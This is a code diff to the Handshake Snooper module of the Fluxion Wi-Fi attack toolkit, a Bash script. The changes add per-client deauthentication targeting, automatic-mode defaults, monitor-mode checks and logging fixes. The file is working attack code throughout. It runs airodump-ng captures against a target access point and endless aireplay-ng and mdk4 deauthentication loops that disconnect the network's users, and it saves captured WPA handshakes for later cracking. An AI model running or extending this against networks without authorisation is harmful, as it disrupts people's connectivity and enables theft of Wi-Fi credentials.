@@ -49,14 +49,17 @@ handshake_snooper_arbiter_daemon() {
   # Cleanup files we've previously created to avoid conflicts.
   sandbox_remove_workfile "$FLUXIONWorkspacePath/capture/dump-*"
 
+  # Truncate the log before opening the viewer so tail -f starts clean,
+  # with no stale content from previous runs and no "file truncated" message.
+  > "$FLUXIONWorkspacePath/handshake_snooper.log"
+
   # Display some feedback to the user to assure verifier is working.
-  xterm $FLUXIONHoldXterm $BOTTOMLEFT -bg "#000000" -fg "#CCCCCC" \
-    -title "Handshake Snooper Arbiter Log" -e \
-    "tail -f \"$FLUXIONWorkspacePath/handshake_snooper.log\"" &
-  local handshake_snooper_arbiter_daemon_viewerPID=$!
+  fluxion_window_open handshake_snooper_arbiter_daemon_viewerPID \
+    "Handshake Snooper Arbiter Log" "$BOTTOMLEFT" "#000000" "#CCCCCC" \
+    "tail -f \"$FLUXIONWorkspacePath/handshake_snooper.log\""
 
   local now=$(env -i date '+%H:%M:%S')
-  echo -e "[$now] $HandshakeSnooperStartingArbiterNotice" > \
+  echo -e "[$now] $HandshakeSnooperStartingArbiterNotice" >> \
     "$FLUXIONWorkspacePath/handshake_snooper.log"
 
   handshake_snooper_start_captor
@@ -69,6 +72,7 @@ handshake_snooper_arbiter_daemon() {
     now=$(env -i date '+%H:%M:%S')
     echo -e "[$now] $(io_dynamic_output $HandshakeSnooperSnoopingForNSecondsNotice)" >> \
       "$FLUXIONWorkspacePath/handshake_snooper.log"
+    fluxion_status "SNOOPING interval=${HandshakeSnooperVerifierInterval}s"
     sleep $HandshakeSnooperVerifierInterval &
     wait $! # Using wait to asynchronously catch flags while waiting.
 
@@ -88,7 +92,7 @@ handshake_snooper_arbiter_daemon() {
           $FLUXIONOutputDevice
       else
         mv "$FLUXIONWorkspacePath/capture/dump-01.cap" \
-           "$FLUXIONWorkspacePath/capture/recent.cap" &> $FLUXIONOutputDevice
+           "$FLUXIONWorkspacePath/capture/recent.cap" &>> $FLUXIONOutputDevice
       fi
     fi
 
@@ -126,6 +130,16 @@ handshake_snooper_arbiter_daemon() {
   # Move handshake to storage if one was acquired.
   mv "$FLUXIONWorkspacePath/capture/recent.cap" \
     "$FLUXIONPath/attacks/Handshake Snooper/handshakes/$FluxionTargetSSIDClean-$FluxionTargetMAC.cap"
+  fluxion_status "HANDSHAKE_CAPTURED path=$FLUXIONPath/attacks/Handshake Snooper/handshakes/$FluxionTargetSSIDClean-$FluxionTargetMAC.cap"
+
+  # Write success flag so the main window polling loop can detect completion
+  # and update its display without waiting for manual user input.
+  touch "$FLUXIONWorkspacePath/handshake_success.flag"
+
+  # Close the log viewer — success feedback is shown in the main window.
+  if [ "$handshake_snooper_arbiter_daemon_viewerPID" ]; then
+    kill $handshake_snooper_arbiter_daemon_viewerPID
+  fi
 
   # Signal parent process the verification terminated.
   kill -s SIGABRT $1
@@ -133,7 +147,7 @@ handshake_snooper_arbiter_daemon() {
 
 handshake_snooper_stop_captor() {
   if [ "$HandshakeSnooperCaptorPID" ]; then
-    kill -s SIGINT $HandshakeSnooperCaptorPID &> $FLUXIONOutputDevice
+    kill -s SIGINT $HandshakeSnooperCaptorPID &>> $FLUXIONOutputDevice
   fi
 
   HandshakeSnooperCaptorPID=""
@@ -145,10 +159,25 @@ handshake_snooper_start_captor() {
 
   handshake_snooper_stop_captor
 
-  xterm $FLUXIONHoldXterm -title "Handshake Captor (CH $FluxionTargetChannel)" \
-    $TOPLEFT -bg "#000000" -fg "#FFFFFF" -e \
-    airodump-ng --ignore-negative-one -d $FluxionTargetMAC -w "$FLUXIONWorkspacePath/capture/dump" -c $FluxionTargetChannel -a $HandshakeSnooperJammerInterface &
-  local parentPID=$!
+  # Ensure jammer interface is in monitor mode and UP before starting captor
+  # This prevents "interface down" errors during tracker restarts
+  # Only set mode if not already in monitor mode to avoid disrupting the interface
+  echo "Verifying captor interface monitor mode..." >> $FLUXIONOutputDevice
+  local currentMode=$(iw dev "$HandshakeSnooperJammerInterface" info 2>/dev/null | grep -oP 'type \K\w+')
+  if [ "$currentMode" != "monitor" ]; then
+    echo "Setting captor interface to monitor mode (current: $currentMode)..." >> $FLUXIONOutputDevice
+    if ! interface_set_mode "$HandshakeSnooperJammerInterface" monitor &>> $FLUXIONOutputDevice; then
+      echo "Warning: Failed to set captor interface to monitor mode" >> $FLUXIONOutputDevice
+    fi
+    sleep 1
+  else
+    echo "Captor interface already in monitor mode, skipping..." >> $FLUXIONOutputDevice
+  fi
+
+  local parentPID
+  fluxion_window_open parentPID \
+    "Handshake Captor (CH $FluxionTargetChannel)" "$TOPLEFT" "#000000" "#FFFFFF" \
+    "airodump-ng --ignore-negative-one -d $FluxionTargetMAC -w \"$FLUXIONWorkspacePath/capture/dump\" -c $FluxionTargetChannel -a $HandshakeSnooperJammerInterface"
 
   while [ ! "$HandshakeSnooperCaptorPID" ]; do
     sleep 1 &
@@ -159,10 +188,11 @@ handshake_snooper_start_captor() {
 
 handshake_snooper_stop_deauthenticator() {
   if [ "$HandshakeSnooperDeauthenticatorPID" ]; then
-    kill $HandshakeSnooperDeauthenticatorPID &> $FLUXIONOutputDevice
+    kill $HandshakeSnooperDeauthenticatorPID &>> $FLUXIONOutputDevice
   fi
 
   HandshakeSnooperDeauthenticatorPID=""
+  sandbox_remove_workfile "$FLUXIONWorkspacePath/mdk4_blacklist.lst"
 }
 
 handshake_snooper_start_deauthenticator() {
@@ -171,25 +201,70 @@ handshake_snooper_start_deauthenticator() {
 
   handshake_snooper_stop_deauthenticator
 
-  # Prepare deauthenticators
-  case "$HandshakeSnooperDeauthenticatorIdentifier" in
-    "$HandshakeSnooperMdk4MethodOption")
-      echo "$FluxionTargetMAC" > $FLUXIONWorkspacePath/mdk4_blacklist.lst ;;
+  # Ensure jammer interface is in monitor mode before starting
+  # This prevents "ARPHRD_IEEE80211" errors during tracker restarts
+  # Only set mode if not already in monitor mode to avoid disrupting the interface
+  echo "Verifying jammer interface monitor mode..." >> $FLUXIONOutputDevice
+  local currentMode=$(iw dev "$HandshakeSnooperJammerInterface" info 2>/dev/null | grep -oP 'type \K\w+')
+  if [ "$currentMode" != "monitor" ]; then
+    echo "Setting jammer interface to monitor mode (current: $currentMode)..." >> $FLUXIONOutputDevice
+    if ! interface_set_mode "$HandshakeSnooperJammerInterface" monitor &>> $FLUXIONOutputDevice; then
+      echo "Warning: Failed to set jammer interface to monitor mode" >> $FLUXIONOutputDevice
+    fi
+    sleep 1
+  else
+    echo "Jammer interface already in monitor mode, skipping..." >> $FLUXIONOutputDevice
+  fi
+
+  local targetClients=""
+  local targetMode="all"
+  case "$HandshakeSnooperTargetClients" in
+    broadcast|"")
+      targetMode="broadcast"
+      ;;
+    all)
+      targetMode="all"
+      targetClients="${FluxionTargetClientsMAC[*]}"
+      ;;
+    *)
+      targetMode="subset"
+      targetClients="$HandshakeSnooperTargetClients"
+      ;;
   esac
+
+  if [ "$targetMode" = "all" ] && [ ! "$targetClients" ]; then
+    targetMode="broadcast"
+  fi
+
+  local deauthWindowTitle="Deauthenticating all clients on $FluxionTargetSSID"
+  if [ "$targetMode" = "subset" ]; then
+    deauthWindowTitle="Deauthenticating selected clients on $FluxionTargetSSID"
+  fi
 
   # Start deauthenticators.
   case "$HandshakeSnooperDeauthenticatorIdentifier" in
     "$HandshakeSnooperAireplayMethodOption")
-      xterm $FLUXIONHoldXterm $BOTTOMRIGHT -bg "#000000" -fg "#FF0009" \
-        -title "Deauthenticating all clients on $FluxionTargetSSID" -e \
-        "while true; do sleep 7; timeout 3 aireplay-ng --deauth=100 -a $FluxionTargetMAC --ignore-negative-one $HandshakeSnooperJammerInterface; done" &
-      HandshakeSnooperDeauthenticatorPID=$!
+      if [ "$targetClients" ]; then
+        fluxion_window_open HandshakeSnooperDeauthenticatorPID \
+          "$deauthWindowTitle" "$BOTTOMRIGHT" "#000000" "#FF0009" \
+          "while true; do sleep 7; for client in $targetClients; do timeout 3 aireplay-ng --deauth=100 -a $FluxionTargetMAC -c \$client --ignore-negative-one $HandshakeSnooperJammerInterface; done; done"
+      else
+        fluxion_window_open HandshakeSnooperDeauthenticatorPID \
+          "$deauthWindowTitle" "$BOTTOMRIGHT" "#000000" "#FF0009" \
+          "while true; do sleep 7; timeout 3 aireplay-ng --deauth=100 -a $FluxionTargetMAC --ignore-negative-one $HandshakeSnooperJammerInterface; done"
+      fi
     ;;
     "$HandshakeSnooperMdk4MethodOption")
-            xterm $FLUXIONHoldXterm $BOTTOMRIGHT -bg "#000000" -fg "#FF0009" \
-                -title "Deauthenticating all clients on $FluxionTargetSSID" -e \
-                "while true; do sleep 7; timeout 3 mdk4 $HandshakeSnooperJammerInterface d -b $FLUXIONWorkspacePath/mdk4_blacklist.lst -c $FluxionTargetChannel; done" &
-            HandshakeSnooperDeauthenticatorPID=$!
+      if [ "$targetMode" = "subset" ]; then
+        printf '%s\n' $targetClients > "$FLUXIONWorkspacePath/mdk4_blacklist.lst"
+        fluxion_window_open HandshakeSnooperDeauthenticatorPID \
+          "$deauthWindowTitle" "$BOTTOMRIGHT" "#000000" "#FF0009" \
+          "while true; do sleep 7; timeout 3 mdk4 $HandshakeSnooperJammerInterface d -b \"$FLUXIONWorkspacePath/mdk4_blacklist.lst\" -c $FluxionTargetChannel; done"
+      else
+        fluxion_window_open HandshakeSnooperDeauthenticatorPID \
+          "$deauthWindowTitle" "$BOTTOMRIGHT" "#000000" "#FF0009" \
+          "while true; do sleep 7; timeout 3 mdk4 $HandshakeSnooperJammerInterface d -B $FluxionTargetMAC -c $FluxionTargetChannel; done"
+      fi
     ;;
   esac
 }
@@ -204,6 +279,15 @@ handshake_snooper_set_deauthenticator_identifier() {
   if [ "$HandshakeSnooperDeauthenticatorIdentifier" ]; then return 0; fi
 
   handshake_snooper_unset_deauthenticator_identifier
+
+  if [ "$FLUXIONAuto" ]; then
+    if [ "$FLUXIONDeauthMethod" = "mdk4" ]; then
+      HandshakeSnooperDeauthenticatorIdentifier="$HandshakeSnooperMdk4MethodOption"
+    else
+      HandshakeSnooperDeauthenticatorIdentifier="$HandshakeSnooperAireplayMethodOption"  # Default to aireplay-ng in auto mode until mdk4's traffic-wait issue is fixed upstream.
+    fi
+    return 0
+  fi
 
   local methods=(
     "$HandshakeSnooperMonitorMethodOption"
@@ -224,11 +308,69 @@ handshake_snooper_set_deauthenticator_identifier() {
   fi
 }
 
-handshake_snooper_unset_jammer_interface() {
-  HandshakeSnooperJammerInterfaceOriginal=""
+handshake_snooper_unset_deauth_target() {
+  # Drop the cached client-scan result so the next time we land on the
+  # deauth-target step (e.g. after going back and re-picking an interface)
+  # the station scan runs again instead of reusing stale results.
+  FluxionTargetClientsScanned=""
 
-  if [ ! "$HandshakeSnooperJammerInterface" ]; then return 1; fi
+  if [ ! "$HandshakeSnooperTargetClients" ]; then return 1; fi
+  HandshakeSnooperTargetClients=""
+}
+
+handshake_snooper_set_deauth_target() {
+  if [ "$HandshakeSnooperTargetClients" ]; then return 0; fi
+
+  handshake_snooper_unset_deauth_target
+
+  if [ "$HandshakeSnooperDeauthenticatorIdentifier" = \
+    "$HandshakeSnooperMonitorMethodOption" ]; then
+    HandshakeSnooperTargetClients="broadcast"
+    return 0
+  fi
+
+  if ! interface_is_wireless "$HandshakeSnooperJammerInterface"; then
+    HandshakeSnooperTargetClients="broadcast"
+    return 0
+  fi
+
+  if [ "$FLUXIONAuto" ]; then
+    HandshakeSnooperTargetClients="broadcast"
+    return 0
+  fi
+
+  if [ "$FluxionTargetClientsScanned" != "${FluxionTargetMAC^^}:$FluxionTargetChannel" ]; then
+    echo -e "$FLUXIONVLine $FLUXIONStartingScannerNotice"
+    fluxion_target_scan_clients \
+      "$HandshakeSnooperJammerInterface" "$FluxionTargetMAC" "$FluxionTargetChannel"
+  fi
+
+  local broadcastCapable=0
+  if [ "$HandshakeSnooperDeauthenticatorIdentifier" = \
+    "$HandshakeSnooperAireplayMethodOption" ]; then
+    broadcastCapable=1
+  fi
+
+  local selectedClients
+  if ! fluxion_target_select_clients selectedClients "$broadcastCapable"; then
+    return 1
+  fi
+  HandshakeSnooperTargetClients="${selectedClients:-broadcast}"
+}
+
+handshake_snooper_unset_jammer_interface() {
+  if [ ! "$HandshakeSnooperJammerInterface" ]; then
+    HandshakeSnooperJammerInterfaceOriginal=""
+    return 1
+  fi
+
+  # Deallocate the interface from FluxionInterfaces so it can be reused.
+  # Pass the renamed interface (e.g. fluxwl0) — that's the current real name
+  # in /sys/class/net, which fluxion_deallocate_interface needs for interface_is_real.
+  fluxion_deallocate_interface "$HandshakeSnooperJammerInterface" 2>/dev/null
+
   HandshakeSnooperJammerInterface=""
+  HandshakeSnooperJammerInterfaceOriginal=""
 
   # Check if we're automatically selecting the interface & skip
   # this one if so to take the user back properly.
@@ -247,10 +389,10 @@ handshake_snooper_set_jammer_interface() {
   #  "$HandshakeSnooperMonitorMethodOption" ]; then return 0; fi
 
   if [ ! "$HandshakeSnooperJammerInterfaceOriginal" ]; then
-    echo "Running get jammer interface." > $FLUXIONOutputDevice
+    echo "Running get jammer interface." >> $FLUXIONOutputDevice
     if ! fluxion_get_interface attack_targetting_interfaces \
       "$HandshakeSnooperJammerInterfaceQuery"; then
-      echo "Failed to get jammer interface" > $FLUXIONOutputDevice
+      echo "Failed to get jammer interface" >> $FLUXIONOutputDevice
       return 1
     fi
     HandshakeSnooperJammerInterfaceOriginal=$FluxionInterfaceSelected
@@ -258,13 +400,28 @@ handshake_snooper_set_jammer_interface() {
 
   local selectedInterface=$HandshakeSnooperJammerInterfaceOriginal
 
+  # If the user picked a fluxwl* name from the interface list (already renamed by
+  # the scanner), use it directly — fluxion_allocate_interface would try to rename
+  # it again, and FluxionInterfaces[$fluxwl*] returns the original hw name (reverse
+  # mapping), which no longer exists as an interface name.
+  if [[ "$selectedInterface" == fluxwl* ]]; then
+    HandshakeSnooperJammerInterface="$selectedInterface"
+    local hwName="${FluxionInterfaces[$selectedInterface]}"
+    [ -n "$hwName" ] && HandshakeSnooperJammerInterfaceOriginal="$hwName"
+    return 0
+  fi
+
   if ! fluxion_allocate_interface $selectedInterface; then
-    echo "Failed to allocate jammer interface" > $FLUXIONOutputDevice
+    echo "Failed to allocate jammer interface" >> $FLUXIONOutputDevice
     return 2
   fi
 
-  echo "Succeeded get jammer interface." > $FLUXIONOutputDevice
-  HandshakeSnooperJammerInterface=${FluxionInterfaces[$selectedInterface]}
+  echo "Succeeded get jammer interface." >> $FLUXIONOutputDevice
+
+  # Use the renamed monitor interface (e.g. fluxwl0), not the original name.
+  local jammerIface=${FluxionInterfaces[$selectedInterface]:-$selectedInterface}
+
+  HandshakeSnooperJammerInterface=$jammerIface
 }
 
 handshake_snooper_unset_verifier_identifier() {
@@ -277,15 +434,23 @@ handshake_snooper_set_verifier_identifier() {
 
   handshake_snooper_unset_verifier_identifier
 
+  # cowpatty is the recommended/default handshake verifier for non-interactive
+  # runs. aircrack-ng is offered as an alternative (it can validate modern
+  # WPA2/PMF handshakes that cowpatty rejects, but is more optimistic about
+  # partial captures), as is pyrit when installed.
+  if [ "$FLUXIONAuto" ]; then
+    HandshakeSnooperVerifierIdentifier="cowpatty"
+    return 0
+  fi
+
   local choices=(
     "$FLUXIONHashVerificationMethodAircrackOption"
     "$FLUXIONHashVerificationMethodCowpattyOption"
   )
-  # Add pyrit to the options is available.
+  # Add pyrit to the options if available.
   if [ -x "$(command -v pyrit)" ]; then
     choices+=("$FLUXIONHashVerificationMethodPyritOption")
   fi
-
   choices+=("$FLUXIONGeneralBackOption")
 
   io_query_choice "$FLUXIONHashVerificationMethodQuery" choices[@]
@@ -316,6 +481,11 @@ handshake_snooper_set_verifier_interval() {
 
   handshake_snooper_unset_verifier_interval
 
+  if [ "$FLUXIONAuto" ]; then
+    HandshakeSnooperVerifierInterval=30
+    return 0
+  fi
+
   local choices=("$HandshakeSnooperVerifierInterval30SOption" "$HandshakeSnooperVerifierInterval60SOption" "$HandshakeSnooperVerifierInterval90SOption" "$FLUXIONGeneralBackOption")
   io_query_choice "$HandshakeSnooperVerifierIntervalQuery" choices[@]
 
@@ -342,6 +512,11 @@ handshake_snooper_set_verifier_synchronicity() {
   if [ "$HandshakeSnooperVerifierSynchronicity" ]; then return 0; fi
 
   handshake_snooper_unset_verifier_synchronicity
+
+  if [ "$FLUXIONAuto" ]; then
+    HandshakeSnooperVerifierSynchronicity="non-blocking"
+    return 0
+  fi
 
   local choices=(
     "$HandshakeSnooperVerifierSynchronicityAsynchronousOption"
@@ -414,9 +589,21 @@ attack_targetting_interfaces() {
 }
 
 attack_tracking_interfaces() {
+  # Determine required band from target channel.
+  local __requiredBand=""
+  if [ "$FluxionTargetChannel" ]; then
+    local __ch=$(echo "$FluxionTargetChannel" | grep -oE '[0-9]+' | head -1)
+    if [ -n "$__ch" ] && [ "$__ch" -gt 14 ]; then
+      __requiredBand="5GHz"
+    fi
+  fi
   interface_list_wireless
   local interface
   for interface in "${InterfaceListWireless[@]}"; do
+    if [ "$__requiredBand" ]; then
+      interface_bands "$interface" 2>/dev/null
+      if [[ "${InterfaceBands:-}" != *"$__requiredBand"* ]]; then continue; fi
+    fi
     echo "$interface"
   done
   echo "" # This enables the Skip option.
@@ -428,10 +615,14 @@ unprep_attack() {
   handshake_snooper_unset_verifier_synchronicity
   handshake_snooper_unset_verifier_interval
   handshake_snooper_unset_verifier_identifier
+  handshake_snooper_unset_deauth_target
   handshake_snooper_unset_jammer_interface
   handshake_snooper_unset_deauthenticator_identifier
 
   sandbox_remove_workfile "$FLUXIONWorkspacePath/capture"
+
+  # Always return success to allow tracker channel change handling to continue
+  return 0
 }
 
 prep_attack() {
@@ -444,6 +635,7 @@ prep_attack() {
   local sequence=(
     "set_deauthenticator_identifier"
     "set_jammer_interface"
+    "set_deauth_target"
     "set_verifier_identifier"
     "set_verifier_interval"
     "set_verifier_synchronicity"
@@ -460,30 +652,32 @@ load_attack() {
   local -r configurationPath=$1
 
   local configuration
-  readarray -t configuration < <(more "$configurationPath")
+  readarray -t configuration < "$configurationPath"
 
   HandshakeSnooperDeauthenticatorIdentifier=${configuration[0]}
   HandshakeSnooperJammerInterfaceOriginal=${configuration[1]}
   HandshakeSnooperVerifierIdentifier=${configuration[2]}
   HandshakeSnooperVerifierInterval=${configuration[3]}
   HandshakeSnooperVerifierSynchronicity=${configuration[4]}
+  HandshakeSnooperTargetClients=${configuration[5]:-broadcast}
 }
 
 save_attack() {
   local -r configurationPath=$1
 
   # Store/overwrite attack configuration for pause & resume.
-  # Order: DeauthID, JammerWI, VerifId, VerifInt, VerifSync
+  # Order: DeauthID, JammerWI, VerifId, VerifInt, VerifSync, TargetClients
   echo "$HandshakeSnooperDeauthenticatorIdentifier" > "$configurationPath"
   echo "$HandshakeSnooperJammerInterfaceOriginal" >> "$configurationPath"
   echo "$HandshakeSnooperVerifierIdentifier" >> "$configurationPath"
   echo "$HandshakeSnooperVerifierInterval" >> "$configurationPath"
   echo "$HandshakeSnooperVerifierSynchronicity" >> "$configurationPath"
+  echo "$HandshakeSnooperTargetClients" >> "$configurationPath"
 }
 
 stop_attack() {
   if [ "$HandshakeSnooperArbiterPID" ]; then
-    kill -s SIGABRT $HandshakeSnooperArbiterPID &> $FLUXIONOutputDevice
+    kill -s SIGABRT $HandshakeSnooperArbiterPID &>> $FLUXIONOutputDevice
   fi
 
   HandshakeSnooperArbiterPID=""
@@ -496,7 +690,7 @@ start_attack() {
   if [ "$HandshakeSnooperState" != "Ready" ]; then return 1; fi
   HandshakeSnooperState="Running"
 
-  handshake_snooper_arbiter_daemon $$ &> $FLUXIONOutputDevice &
+  handshake_snooper_arbiter_daemon $$ &>> $FLUXIONOutputDevice &
   HandshakeSnooperArbiterPID=$!
 }
 
